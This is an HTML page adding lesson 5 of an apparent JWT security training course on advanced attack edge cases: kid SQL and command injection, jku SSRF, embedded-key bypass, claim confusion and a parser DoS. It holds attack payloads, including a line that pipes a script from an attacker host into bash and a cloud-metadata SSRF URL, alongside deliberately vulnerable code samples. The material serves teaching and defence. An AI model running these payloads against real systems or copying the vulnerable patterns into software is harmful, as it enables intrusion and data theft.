@@ -1,0 +1,375 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0">
+<title>JWT Security Mastery — Advanced Edge Cases</title>
+<style>
+@import url('https://fonts.googleapis.com/css2?family=JetBrains+Mono:wght@300;400;500;700&family=Space+Grotesk:wght@400;500;700&display=swap');
+*{margin:0;padding:0;box-sizing:border-box}
+:root{--bg:#0a0e17;--bg2:#111827;--bg3:#1a2236;--surface:#1e293b;--border:#2d3a52;--text:#e2e8f0;--text2:#94a3b8;--text3:#64748b;--accent:#00e5a0;--accent2:#00c9ff;--red:#ff4d6a;--orange:#ff9f43;--yellow:#ffd93d;--purple:#a78bfa;--mono:'JetBrains Mono',monospace;--sans:'Space Grotesk',sans-serif}
+body{background:var(--bg);color:var(--text);font-family:var(--sans);line-height:1.6;min-height:100vh;overflow-x:hidden}
+.progress-wrap{position:fixed;top:0;left:0;width:100%;height:3px;background:var(--bg2);z-index:1000}
+.progress-bar{height:100%;background:linear-gradient(90deg,var(--accent),var(--accent2));width:62.5%}
+.topnav{position:fixed;top:3px;left:0;width:100%;background:rgba(10,14,23,.92);backdrop-filter:blur(12px);border-bottom:1px solid var(--border);z-index:999;display:flex;align-items:center;justify-content:space-between;padding:.6rem 1.5rem;font-family:var(--mono);font-size:.82rem}
+.topnav a{color:var(--accent);text-decoration:none}.topnav a:hover{color:var(--accent2)}
+.topnav .page-ind{color:var(--text2)}
+.hamburger{background:none;border:none;color:var(--text);font-size:1.2rem;cursor:pointer;padding:4px 8px}
+.sidebar{position:fixed;top:52px;left:0;width:230px;height:calc(100vh - 52px);background:var(--bg2);border-right:1px solid var(--border);padding:1.2rem .8rem;overflow-y:auto;z-index:998;transform:translateX(-100%);transition:transform .3s}
+.sidebar.open{transform:translateX(0)}
+.sidebar a{display:block;color:var(--text2);text-decoration:none;font-size:.78rem;padding:.45rem .6rem;border-radius:6px;margin-bottom:2px;transition:all .2s;font-family:var(--mono)}
+.sidebar a:hover,.sidebar a.active{background:var(--bg3);color:var(--accent)}
+.sidebar a.active{border-left:2px solid var(--accent)}
+.main{margin-top:52px;padding:2.5rem 2rem;max-width:960px;margin-left:auto;margin-right:auto}
+@media(min-width:1100px){.sidebar{transform:translateX(0)}.main{margin-left:230px;max-width:820px}}
+.section-title{font-size:1.3rem;font-weight:700;margin:2.5rem 0 1rem;position:relative;padding-left:1rem}
+.section-title::before{content:'';position:absolute;left:0;top:4px;bottom:4px;width:3px;background:var(--accent);border-radius:2px}
+.page-header{font-size:1.8rem;font-weight:700;margin-bottom:.4rem}
+.page-sub{color:var(--text2);font-size:.92rem;margin-bottom:2rem}
+code{font-family:var(--mono);background:var(--bg3);padding:2px 6px;border-radius:4px;font-size:.82rem;color:var(--accent)}
+
+/* Edge case cards */
+.edge-card{background:var(--surface);border:1px solid var(--border);border-radius:12px;margin-bottom:1.2rem;overflow:hidden;transition:border-color .2s}
+.edge-card:hover{border-color:var(--accent)}
+.edge-header{padding:1.2rem 1.5rem;cursor:pointer;display:flex;justify-content:space-between;align-items:center}
+.edge-header h3{font-size:.9rem;font-family:var(--mono);flex:1}
+.edge-header .tag{font-size:.65rem;padding:2px 8px;border-radius:4px;font-family:var(--mono);margin-left:.5rem;flex-shrink:0}
+.tag-critical{background:rgba(255,77,106,.15);color:var(--red)}
+.tag-high{background:rgba(255,159,67,.15);color:var(--orange)}
+.tag-medium{background:rgba(255,217,61,.15);color:var(--yellow)}
+.tag-obscure{background:rgba(167,139,250,.15);color:var(--purple)}
+.edge-chevron{color:var(--text3);font-size:1rem;transition:transform .3s}
+.edge-card.open .edge-chevron{transform:rotate(180deg)}
+.edge-body{padding:0 1.5rem;max-height:0;overflow:hidden;transition:max-height .4s ease,padding .3s}
+.edge-card.open .edge-body{max-height:2000px;padding:0 1.5rem 1.5rem}
+.edge-body p{font-size:.85rem;color:var(--text2);margin-bottom:.6rem}
+.edge-body .code-block{background:var(--bg);border:1px solid var(--border);border-radius:8px;padding:.8rem;font-family:var(--mono);font-size:.72rem;color:var(--text2);margin:.8rem 0;overflow-x:auto;white-space:pre;line-height:1.6}
+.edge-body .code-block .hl{color:var(--red);font-weight:700}
+.edge-body .code-block .hl-g{color:var(--accent)}
+
+.insight{background:var(--bg3);border-left:3px solid var(--purple);border-radius:0 8px 8px 0;padding:1rem 1.2rem;margin:1rem 0;font-size:.82rem;color:var(--text2)}
+.insight strong{color:var(--purple)}
+
+.danger-callout{background:rgba(255,77,106,.05);border-left:3px solid var(--red);border-radius:0 8px 8px 0;padding:1rem 1.2rem;margin:1.2rem 0;font-size:.85rem;color:var(--text2)}
+.danger-callout strong{color:var(--red)}
+
+.nav-bottom{display:flex;justify-content:space-between;margin-top:3rem;padding-top:1.5rem;border-top:1px solid var(--border)}
+.nav-bottom a{color:var(--accent);text-decoration:none;font-family:var(--mono);font-size:.85rem}
+</style>
+</head>
+<body>
+<div class="progress-wrap"><div class="progress-bar"></div></div>
+<nav class="topnav">
+  <button class="hamburger" onclick="document.querySelector('.sidebar').classList.toggle('open')">&#9776;</button>
+  <a href="page4.html">&larr; Prev</a>
+  <span class="page-ind">5 / 8</span>
+  <a href="page6.html">Next &rarr;</a>
+</nav>
+<aside class="sidebar">
+  <a href="index.html">1. Welcome &amp; Big Picture</a>
+  <a href="page2.html">2. Core Concepts A</a>
+  <a href="page3.html">3. Core Concepts B</a>
+  <a href="page4.html">4. Request/Response Lab</a>
+  <a href="page5.html" class="active">5. Advanced Edge Cases</a>
+  <a href="page6.html">6. CVE Deep-Dives</a>
+  <a href="page7.html">7. Mastery MCQ Challenge</a>
+  <a href="page8.html">8. Summary &amp; Cert</a>
+</aside>
+<main class="main">
+  <h1 class="page-header">Advanced Edge Cases &amp; Obscure Knowledge</h1>
+  <p class="page-sub">The facts that separate the top 10%. Click each card to expand the details — these are the gotchas most people miss.</p>
+
+  <h2 class="section-title">Header Injection Deep Cuts</h2>
+
+  <div class="edge-card" onclick="this.classList.toggle('open')">
+    <div class="edge-header">
+      <h3>SQL Injection via kid Parameter</h3>
+      <span class="tag tag-critical">CRITICAL</span>
+      <span class="edge-chevron">▼</span>
+    </div>
+    <div class="edge-body">
+      <p>The <code>kid</code> (Key ID) parameter tells the server which key to use. If the server builds a SQL query with it, you get SQL injection in the authentication layer.</p>
+      <div class="code-block"><span class="hl">// Vulnerable server code</span>
+def get_key(kid):
+    query = f"SELECT key FROM keys WHERE id = '<span class="hl">{kid}</span>'"
+    return db.execute(query)
+
+<span class="hl">// Attacker's header</span>
+{
+  "alg": "HS256",
+  "kid": "<span class="hl">key123' UNION SELECT 'secret' FROM users WHERE '1'='1</span>"
+}
+
+<span class="hl-g">// Result: Server uses 'secret' as the HMAC key
+// Attacker signs token with 'secret' → valid signature!</span></div>
+      <p>Also try time-based blind SQLi: <code>"kid": "' AND SLEEP(5)--"</code> to confirm the injection exists before extracting data.</p>
+      <div class="insight"><strong>Interview tip:</strong> When asked about JWT header attacks, most candidates only mention the "none" algorithm. Mentioning SQL injection via kid immediately shows advanced knowledge.</div>
+    </div>
+  </div>
+
+  <div class="edge-card" onclick="this.classList.toggle('open')">
+    <div class="edge-header">
+      <h3>Command Injection via kid</h3>
+      <span class="tag tag-critical">CRITICAL</span>
+      <span class="edge-chevron">▼</span>
+    </div>
+    <div class="edge-body">
+      <p>If the server uses <code>os.popen()</code> or <code>exec()</code> to read key files, the kid becomes a command injection vector.</p>
+      <div class="code-block"><span class="hl">// Vulnerable code</span>
+def get_key(kid):
+    key = os.popen(f'cat /keys/<span class="hl">{kid}</span>.pem').read()
+    return key
+
+<span class="hl">// Attacker's header</span>
+{"kid": "<span class="hl">x; curl http://attacker.com/shell.sh | bash #</span>"}
+
+<span class="hl-g">// Executes: cat /keys/x; curl http://attacker.com/shell.sh | bash #.pem
+// → Remote Code Execution!</span></div>
+      <p>This escalates from authentication bypass to full server compromise.</p>
+    </div>
+  </div>
+
+  <div class="edge-card" onclick="this.classList.toggle('open')">
+    <div class="edge-header">
+      <h3>JKU Header → SSRF Chain</h3>
+      <span class="tag tag-high">HIGH</span>
+      <span class="edge-chevron">▼</span>
+    </div>
+    <div class="edge-body">
+      <p>The <code>jku</code> (JWK Set URL) header tells the server where to fetch public keys. If the server follows this URL, you can point it to internal services.</p>
+      <div class="code-block"><span class="hl">// SSRF via jku</span>
+{"alg": "RS256", "jku": "<span class="hl">http://169.254.169.254/latest/meta-data/</span>"}
+<span class="hl-g">// → Server fetches cloud metadata (AWS credentials!)</span>
+
+<span class="hl">// DNS rebinding</span>
+{"alg": "RS256", "jku": "<span class="hl">https://rebind.attacker.com/jwks.json</span>"}
+<span class="hl-g">// → Domain resolves to internal IP after initial DNS check</span>
+
+<span class="hl">// Redirect chain</span>
+{"alg": "RS256", "jku": "<span class="hl">https://short.url/abc</span>"}
+<span class="hl-g">// → Redirect to internal endpoint</span></div>
+      <p>Even if the server validates the jku domain, test for DNS rebinding and open redirects in trusted domains.</p>
+    </div>
+  </div>
+
+  <div class="edge-card" onclick="this.classList.toggle('open')">
+    <div class="edge-header">
+      <h3>JWK Embedded Key (CVE-2018-0114 Pattern)</h3>
+      <span class="tag tag-critical">CRITICAL</span>
+      <span class="edge-chevron">▼</span>
+    </div>
+    <div class="edge-body">
+      <p>The <code>jwk</code> header lets you embed a public key directly in the token. If the server trusts this embedded key, you can sign with your own key pair.</p>
+      <div class="code-block"><span class="hl">// Self-signed attack</span>
+1. Generate YOUR RSA key pair
+2. Embed YOUR public key in the jwk header
+3. Sign the token with YOUR private key
+4. Server extracts jwk from header
+5. Uses YOUR public key to verify
+6. Signature matches → <span class="hl">authentication bypass!</span>
+
+<span class="hl-g">// The fix: NEVER trust keys from the token itself
+// Always use a pre-configured trusted key store</span></div>
+      <p>This is essentially "self-signed authentication" — like presenting your own ID card that you printed yourself.</p>
+    </div>
+  </div>
+
+  <h2 class="section-title">Claims &amp; Lifecycle Edge Cases</h2>
+
+  <div class="edge-card" onclick="this.classList.toggle('open')">
+    <div class="edge-header">
+      <h3>Issuer Array Bypass (CVE-2025-30144)</h3>
+      <span class="tag tag-high">2025 CVE</span>
+      <span class="edge-chevron">▼</span>
+    </div>
+    <div class="edge-body">
+      <p>The fast-jwt library accepted arrays as valid issuer values. The validation logic checks if the array <em>contains</em> a trusted issuer, but downstream code uses the <em>first</em> element.</p>
+      <div class="code-block"><span class="hl">// Attack payload</span>
+{
+  "iss": [
+    "<span class="hl">https://attacker-controlled.com</span>",  ← used by parsers
+    "<span class="hl-g">https://valid-iss.com</span>"            ← passes validation
+  ],
+  "sub": "victim_user",
+  "role": "admin"
+}
+
+<span class="hl">// Validation: iss.includes('valid-iss.com') → TRUE ✓</span>
+<span class="hl">// Downstream: iss[0] → 'attacker-controlled.com'</span>
+<span class="hl-g">// Result: SSO hijacking, identity provider confusion</span></div>
+      <div class="insight"><strong>The deeper lesson:</strong> RFC 7519 says <code>iss</code> should be a StringOrURI. Arrays aren't part of the spec but libraries sometimes accept them due to loose typing. Always validate the TYPE of claims, not just their content.</div>
+    </div>
+  </div>
+
+  <div class="edge-card" onclick="this.classList.toggle('open')">
+    <div class="edge-header">
+      <h3>Refresh Token Race Condition (2025 Research)</h3>
+      <span class="tag tag-medium">MEDIUM</span>
+      <span class="edge-chevron">▼</span>
+    </div>
+    <div class="edge-body">
+      <p>In refresh token rotation, sending 50 simultaneous refresh requests can create multiple valid sessions from a single token, or invalidate the legitimate user's session.</p>
+      <div class="code-block"><span class="hl">// Timeline of race condition</span>
+Request A sends refresh_token_v1 ─────→ Gets tokens v2
+Request B sends refresh_token_v1 ─────→ Gets tokens v3
+                                          (races A!)
+
+<span class="hl">// Both succeed because the "invalidate old token"</span>
+<span class="hl">// step hasn't committed before B reads</span>
+
+<span class="hl-g">// Prevention: Cookie expiration skew</span>
+<span class="hl-g">// Cookie expires 30 seconds BEFORE server-side expiration</span>
+<span class="hl-g">// Browser stops sending cookie before server expires it</span>
+<span class="hl-g">// → Eliminates the race window</span></div>
+    </div>
+  </div>
+
+  <div class="edge-card" onclick="this.classList.toggle('open')">
+    <div class="edge-header">
+      <h3>JTI Collision Attack</h3>
+      <span class="tag tag-obscure">OBSCURE</span>
+      <span class="edge-chevron">▼</span>
+    </div>
+    <div class="edge-body">
+      <p>If the <code>jti</code> (JWT ID) is predictable (e.g., <code>token_1714567890000</code>), an attacker can pre-generate tokens with future JTI values, causing revocation confusion.</p>
+      <div class="code-block"><span class="hl">// Vulnerable JTI generation</span>
+function generateJTI() {
+    return `token_${Date.now()}`; <span class="hl">// Predictable!</span>
+}
+
+<span class="hl">// Attack</span>
+1. Predict JTI for token issued in 5 seconds
+2. Create token with that predicted JTI
+3. When server issues real token with same JTI...
+4. Revoking one revokes both (or neither!)
+
+<span class="hl-g">// Fix: Use crypto.randomBytes(16).toString('hex')</span></div>
+    </div>
+  </div>
+
+  <div class="edge-card" onclick="this.classList.toggle('open')">
+    <div class="edge-header">
+      <h3>Missing JTI = Unrevocable Tokens</h3>
+      <span class="tag tag-high">HIGH</span>
+      <span class="edge-chevron">▼</span>
+    </div>
+    <div class="edge-body">
+      <p>If a token has no <code>jti</code> field, the server can't add it to a revocation list. The token lives until expiration, even after logout or password change.</p>
+      <div class="code-block"><span class="hl">// Vulnerable revocation check</span>
+async function isTokenRevoked(token) {
+    const { jti } = token;
+    if (<span class="hl">!jti</span>) {
+        return false; <span class="hl">// No JTI? Assume valid!</span>
+    }
+    return await revokedTokens.has(jti);
+}
+
+<span class="hl">// Attack: Remove jti from forged token</span>
+<span class="hl">// Token survives logout, password reset, account deletion</span></div>
+      <div class="insight"><strong>Test this:</strong> Log out, then replay the old token. If it still works, the application lacks proper token revocation. This is extremely common in microservices where each service trusts JWT claims without checking a revocation list.</div>
+    </div>
+  </div>
+
+  <div class="edge-card" onclick="this.classList.toggle('open')">
+    <div class="edge-header">
+      <h3>Cross-Tenant Access via tenant_id</h3>
+      <span class="tag tag-critical">CRITICAL</span>
+      <span class="edge-chevron">▼</span>
+    </div>
+    <div class="edge-body">
+      <p>Multi-tenant SaaS apps often put <code>tenant_id</code> in the JWT. If the server doesn't verify that the user actually belongs to that tenant, you can access another organization's data.</p>
+      <div class="code-block"><span class="hl">// Original token (Hospital A)</span>
+{
+  "user_id": "tech_123",
+  "tenant_id": "<span class="hl">hospital_a_uuid</span>",
+  "role": "technician"
+}
+
+<span class="hl">// Modified token (Hospital B)</span>
+{
+  "user_id": "tech_123",
+  "tenant_id": "<span class="hl">hospital_b_uuid</span>",  ← changed!
+  "role": "admin"
+}
+
+<span class="hl-g">// Real case: $12,000 bounty, 50,000+ patient records exposed
+// HIPAA violation in healthcare SaaS</span></div>
+    </div>
+  </div>
+
+  <div class="edge-card" onclick="this.classList.toggle('open')">
+    <div class="edge-header">
+      <h3>Token Sidejacking Protection Bypass</h3>
+      <span class="tag tag-obscure">OBSCURE</span>
+      <span class="edge-chevron">▼</span>
+    </div>
+    <div class="edge-body">
+      <p>Some implementations bind JWTs to a device by hashing a random cookie value and storing the hash in the JWT. If the hash uses a weak algorithm or the cookie is accessible, the binding breaks.</p>
+      <div class="code-block"><span class="hl">// How device binding works</span>
+1. Server generates random string → stores in httpOnly cookie
+2. SHA256(random_string) → stored as 'device_hash' in JWT
+3. On each request: hash(cookie) must match JWT's device_hash
+
+<span class="hl">// Bypass scenarios:</span>
+• XSS on subdomain reads cookie (if not strict enough)
+• Cookie not set to Secure → intercepted via HTTP downgrade
+• Hash stored in JWT is compared incorrectly (timing attack)
+• Cookie SameSite not set → CSRF reads the device_hash</div>
+      <div class="insight"><strong>2025 best practice:</strong> Use <code>httpOnly + Secure + SameSite=Strict</code> cookies for the device binding value. Never expose the raw value in JavaScript-accessible storage.</div>
+    </div>
+  </div>
+
+  <h2 class="section-title">Secrets &amp; Infrastructure</h2>
+
+  <div class="edge-card" onclick="this.classList.toggle('open')">
+    <div class="edge-header">
+      <h3>Hard-Coded Secrets in Firmware</h3>
+      <span class="tag tag-critical">CVE-2025-6950</span>
+      <span class="edge-chevron">▼</span>
+    </div>
+    <div class="edge-body">
+      <p>Network devices (Moxa routers, IoT platforms) ship with JWT secrets baked into firmware. Extract with <code>binwalk</code>, then forge admin tokens for every device running that firmware version.</p>
+      <div class="code-block"><span class="hl">// Extract and search</span>
+binwalk -e device_firmware.bin
+grep -r "jwt" extracted_firmware/
+grep -r "HS256" extracted_firmware/
+grep -rE "(jwt|token)_(secret|key)" .
+
+<span class="hl-g">// Found: JWT_SECRET = "cloud_update_2024"
+// Impact: Remote device takeover across entire fleet</span></div>
+    </div>
+  </div>
+
+  <div class="edge-card" onclick="this.classList.toggle('open')">
+    <div class="edge-header">
+      <h3>Memory Exhaustion via Malformed JWT (CVE-2025-27144)</h3>
+      <span class="tag tag-high">DOS</span>
+      <span class="edge-chevron">▼</span>
+    </div>
+    <div class="edge-body">
+      <p>The Go go-jose library would crash when parsing JWTs with excessive periods. <code>header.payload.......10000 dots</code> caused exponential memory allocation.</p>
+      <div class="code-block"><span class="hl">// Malicious token</span>
+malicious = f"{header}.{payload}{'.' * 10000}"
+
+<span class="hl">// Vulnerable Go code</span>
+parts := strings.Split(token, ".") <span class="hl">// 10,000+ allocations!</span>
+
+<span class="hl-g">// Fix: Validate structure BEFORE parsing</span>
+if strings.Count(token, ".") != 2 {
+    return errors.New("invalid token format")
+}</div>
+      <p>This is a Denial of Service attack — different from the usual auth bypass, but equally impactful for API availability.</p>
+    </div>
+  </div>
+
+  <div class="danger-callout">
+    <strong>Token storage hierarchy (2025 standard):</strong> httpOnly + Secure + SameSite=Strict cookie is the gold standard for web apps. localStorage is XSS-vulnerable. Memory-only is safest but lost on refresh. Never store JWTs in regular cookies or URL parameters.
+  </div>
+
+  <div class="nav-bottom">
+    <a href="page4.html">&larr; Request/Response Lab</a>
+    <a href="page6.html">CVE Deep-Dives &rarr;</a>
+  </div>
+</main>
+</body>
+</html>
